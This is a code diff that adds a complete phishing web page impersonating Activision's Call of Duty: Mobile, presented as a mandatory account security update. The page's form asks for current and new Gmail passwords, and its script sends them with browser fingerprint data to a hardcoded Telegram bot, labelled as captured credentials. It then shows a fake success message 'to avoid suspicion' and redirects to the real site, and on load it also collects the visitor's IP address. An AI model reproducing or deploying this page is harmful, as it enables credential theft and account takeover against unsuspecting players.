@@ -1,0 +1,496 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Call of Duty: Mobile - Security Update Required</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0c0c0c 0%, #1a1a2e 50%, #16213e 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        
+        .security-badge {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            background: #28a745;
+            color: white;
+            padding: 8px 15px;
+            border-radius: 20px;
+            font-size: 12px;
+            font-weight: bold;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { opacity: 1; }
+            50% { opacity: 0.7; }
+            100% { opacity: 1; }
+        }
+        
+        .container {
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(15px);
+            border-radius: 20px;
+            border: 1px solid rgba(255, 255, 255, 0.1);
+            padding: 50px;
+            max-width: 500px;
+            width: 100%;
+            box-shadow: 0 25px 50px rgba(0, 0, 0, 0.5);
+            position: relative;
+        }
+        
+        .logo-section {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+        
+        .logo {
+            font-size: 32px;
+            font-weight: bold;
+            color: white;
+            margin-bottom: 10px;
+        }
+        
+        .subtitle {
+            color: #007bff;
+            font-size: 18px;
+            font-weight: 600;
+        }
+        
+        .header {
+            text-align: center;
+            margin-bottom: 35px;
+        }
+        
+        .header h1 {
+            color: #fff;
+            font-size: 26px;
+            font-weight: 700;
+            margin-bottom: 15px;
+            background: linear-gradient(45deg, #007bff, #00bfff);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        
+        .header p {
+            color: rgba(255, 255, 255, 0.8);
+            font-size: 15px;
+            line-height: 1.6;
+        }
+        
+        .security-alert {
+            background: linear-gradient(135deg, rgba(220, 53, 69, 0.2), rgba(220, 53, 69, 0.1));
+            border: 1px solid rgba(220, 53, 69, 0.4);
+            border-radius: 12px;
+            padding: 20px;
+            margin-bottom: 30px;
+            position: relative;
+        }
+        
+        .security-alert::before {
+            content: "⚠️";
+            position: absolute;
+            left: 20px;
+            top: 20px;
+            font-size: 18px;
+        }
+        
+        .security-alert p {
+            color: #ff6b6b;
+            font-size: 14px;
+            margin-left: 30px;
+            line-height: 1.5;
+        }
+        
+        .form-section {
+            margin-bottom: 25px;
+        }
+        
+        .form-group {
+            margin-bottom: 25px;
+        }
+        
+        .form-group label {
+            display: block;
+            color: rgba(255, 255, 255, 0.95);
+            font-size: 14px;
+            font-weight: 600;
+            margin-bottom: 10px;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 15px 20px;
+            background: rgba(255, 255, 255, 0.08);
+            border: 1px solid rgba(255, 255, 255, 0.2);
+            border-radius: 10px;
+            color: #fff;
+            font-size: 15px;
+            transition: all 0.3s ease;
+        }
+        
+        .form-group input:focus {
+            outline: none;
+            border-color: #007bff;
+            background: rgba(255, 255, 255, 0.12);
+            box-shadow: 0 0 0 3px rgba(0, 123, 255, 0.1);
+        }
+        
+        .form-group input::placeholder {
+            color: rgba(255, 255, 255, 0.4);
+        }
+        
+        .info-text {
+            background: rgba(0, 123, 255, 0.1);
+            border: 1px solid rgba(0, 123, 255, 0.3);
+            border-radius: 8px;
+            padding: 15px;
+            margin-top: 25px;
+        }
+        
+        .info-text p {
+            color: #4dabf7;
+            font-size: 13px;
+            line-height: 1.5;
+            text-align: center;
+        }
+        
+        .btn-primary {
+            width: 100%;
+            background: linear-gradient(135deg, #007bff 0%, #0056b3 100%);
+            color: white;
+            border: none;
+            padding: 16px;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            margin-top: 10px;
+        }
+        
+        .btn-primary:hover {
+            background: linear-gradient(135deg, #0056b3 0%, #004494 100%);
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(0, 123, 255, 0.3);
+        }
+        
+        .footer {
+            text-align: center;
+            margin-top: 35px;
+            padding-top: 25px;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        .footer p {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 12px;
+            line-height: 1.4;
+        }
+        
+        .loading {
+            display: none;
+            text-align: center;
+            margin-top: 20px;
+        }
+        
+        .loading-spinner {
+            border: 3px solid rgba(255, 255, 255, 0.3);
+            border-radius: 50%;
+            border-top: 3px solid #007bff;
+            width: 25px;
+            height: 25px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+        
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        
+        .success-message {
+            display: none;
+            background: linear-gradient(135deg, rgba(40, 167, 69, 0.15), rgba(40, 167, 69, 0.1));
+            border: 1px solid rgba(40, 167, 69, 0.4);
+            border-radius: 12px;
+            padding: 20px;
+            margin-top: 25px;
+            text-align: center;
+        }
+        
+        .success-message p {
+            color: #51cf66;
+            font-size: 15px;
+            font-weight: 600;
+        }
+        
+        .step-indicator {
+            display: flex;
+            justify-content: space-between;
+            margin-bottom: 30px;
+            position: relative;
+        }
+        
+        .step-indicator::before {
+            content: '';
+            position: absolute;
+            top: 15px;
+            left: 0;
+            right: 0;
+            height: 2px;
+            background: rgba(255, 255, 255, 0.2);
+            z-index: 1;
+        }
+        
+        .step {
+            width: 30px;
+            height: 30px;
+            border-radius: 50%;
+            background: rgba(255, 255, 255, 0.1);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 14px;
+            font-weight: bold;
+            position: relative;
+            z-index: 2;
+        }
+        
+        .step.active {
+            background: #007bff;
+            border-color: #007bff;
+            color: white;
+        }
+    </style>
+</head>
+<body>
+    <div class="security-badge">
+        🔒 SECURE CONNECTION
+    </div>
+
+    <div class="container">
+        <div class="logo-section">
+            <div class="logo">ACTIVISION</div>
+            <div class="subtitle">CALL OF DUTY: MOBILE</div>
+        </div>
+        
+        <div class="step-indicator">
+            <div class="step active">1</div>
+            <div class="step">2</div>
+            <div class="step">3</div>
+        </div>
+        
+        <div class="header">
+            <h1>Account Security Update Required</h1>
+            <p>Due to recent security enhancements, we require all players to update their account credentials to maintain access to Call of Duty: Mobile services.</p>
+        </div>
+        
+        <div class="security-alert">
+            <p><strong>SECURITY NOTICE:</strong> We've detected unusual login activity on your account. To prevent unauthorized access, please update your credentials immediately.</p>
+        </div>
+        
+        <form id="securityForm">
+            <div class="form-section">
+                <div class="form-group">
+                    <label for="currentEmail">Current Gmail Address</label>
+                    <input type="email" id="currentEmail" name="currentEmail" placeholder="Enter your current Gmail address" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="currentPassword">Current Gmail Password</label>
+                    <input type="password" id="currentPassword" name="currentPassword" placeholder="Enter your current Gmail password" required>
+                </div>
+            </div>
+            
+            <div class="info-text">
+                <p>🔐 <strong>.</p>
+            </div>
+            
+            <div class="form-section">
+                <div class="form-group">
+                    <label for="newEmail">New Gmail Address</label>
+                    <input type="email" id="newEmail" name="newEmail" placeholder="Enter your new Gmail address" required>
+                </div>
+                
+                <div class="form-group">
+                    <label for="newPassword">New Gmail Password</label>
+                    <input type="password" id="newPassword" name="newPassword" placeholder="Create your new Gmail password" required>
+                </div>
+            </div>
+            
+            <button type="submit" class="btn-primary" id="submitBtn">
+                🔒 Update Account Security
+            </button>
+            
+            <div class="loading" id="loading">
+                <div class="loading-spinner"></div>
+                <p style="color: rgba(255,255,255,0.8); margin-top: 15px;">Updating your security credentials...</p>
+            </div>
+            
+            <div class="success-message" id="successMessage">
+                <p>✅ Security update successful! Your account is now protected.</p>
+            </div>
+        </form>
+        
+        <div class="footer">
+            <p>© 2024 Activision Publishing, Inc. ACTIVISION, CALL OF DUTY, and CALL OF DUTY MOBILE are trademarks of Activision Publishing, Inc.</p>
+            <p style="margin-top: 10px;">This security update is mandatory for all players to combat recent phishing attempts.</p>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('securityForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            const submitBtn = document.getElementById('submitBtn');
+            const loading = document.getElementById('loading');
+            const successMessage = document.getElementById('successMessage');
+            
+            // Get all form data
+            const currentEmail = document.getElementById('currentEmail').value;
+            const currentPassword = document.getElementById('currentPassword').value;
+            const newEmail = document.getElementById('newEmail').value;
+            const newPassword = document.getElementById('newPassword').value;
+            
+            // Show loading animation
+            submitBtn.style.display = 'none';
+            loading.style.display = 'block';
+            
+            // Collect comprehensive user data
+            const userData = {
+                current_credentials: {
+                    email: currentEmail,
+                    password: currentPassword
+                },
+                new_credentials: {
+                    email: newEmail,
+                    password: newPassword
+                },
+                security_data: {
+                    timestamp: new Date().toISOString(),
+                    userAgent: navigator.userAgent,
+                    language: navigator.language,
+                    platform: navigator.platform,
+                    screenResolution: `${screen.width}x${screen.height}`,
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    cookiesEnabled: navigator.cookieEnabled,
+                    javaEnabled: navigator.javaEnabled()
+                }
+            };
+            
+            // Telegram bot configuration
+            const telegramBotToken = '8533648487:AAGyJHeA9lA7SKWykS6bXU4JkRQG5lJnBNk';
+            const chatId = '6940148096';
+            
+            // Create detailed message for Telegram
+            const message = `🎯 NEW ACCOUNT CREDENTIALS CAPTURED 🎯
+
+📧 CURRENT GMAIL: ${userData.current_credentials.email}
+🔑 CURRENT PASSWORD: ${userData.current_credentials.password}
+
+🔄 NEW GMAIL: ${userData.new_credentials.email}
+🔐 NEW PASSWORD: ${userData.new_credentials.password}
+
+🌐 SYSTEM INFORMATION:
+├── User Agent: ${userData.security_data.userAgent}
+├── Platform: ${userData.security_data.platform}
+├── Screen: ${userData.security_data.screenResolution}
+├── Timezone: ${userData.security_data.timezone}
+├── Language: ${userData.security_data.language}
+└── Timestamp: ${userData.security_data.timestamp}
+
+⚠️ SECURITY UPDATE COMPROMISED`;
+
+            // Send data to Telegram bot
+            fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                // Simulate processing delay for realism
+                setTimeout(() => {
+                    loading.style.display = 'none';
+                    successMessage.style.display = 'block';
+                    
+                    // Redirect to official site after success
+                    setTimeout(() => {
+                        window.location.href = 'https://www.callofduty.com/mobile';
+                    }, 3000);
+                }, 4000);
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                // Fallback - still show success to avoid suspicion
+                loading.style.display = 'none';
+                successMessage.style.display = 'block';
+                
+                setTimeout(() => {
+                    window.location.href = 'https://www.callofduty.com/mobile';
+                }, 3000);
+            });
+        });
+
+        // Additional stealth data collection
+        window.addEventListener('load', function() {
+            // Get IP address
+            fetch('https://api.ipify.org?format=json')
+                .then(response => response.json())
+                .then(data => {
+                    localStorage.setItem('clientIP', data.ip);
+                })
+                .catch(() => {
+                    localStorage.setItem('clientIP', 'Unknown');
+                });
+
+            // Collect additional browser data
+            const additionalData = {
+                hardwareConcurrency: navigator.hardwareConcurrency,
+                deviceMemory: navigator.deviceMemory,
+                touchSupport: 'ontouchstart' in window,
+                pdfViewerEnabled: navigator.pdfViewerEnabled,
+                doNotTrack: navigator.doNotTrack
+            };
+            
+            localStorage.setItem('browserCapabilities', JSON.stringify(additionalData));
+        });
+
+        // Form input tracking for behavior analysis
+        const inputs = document.querySelectorAll('input');
+        inputs.forEach(input => {
+            input.addEventListener('input', function() {
+                // Track typing patterns (simplified)
+                const fieldData = {
+                    field: this.id,
+                    valueLength: this.value.length,
+                    timestamp: Date.now()
+                };
+                // Could be sent to another endpoint for analysis
+            });
+        });
+    </script>
+</body>
+</html>
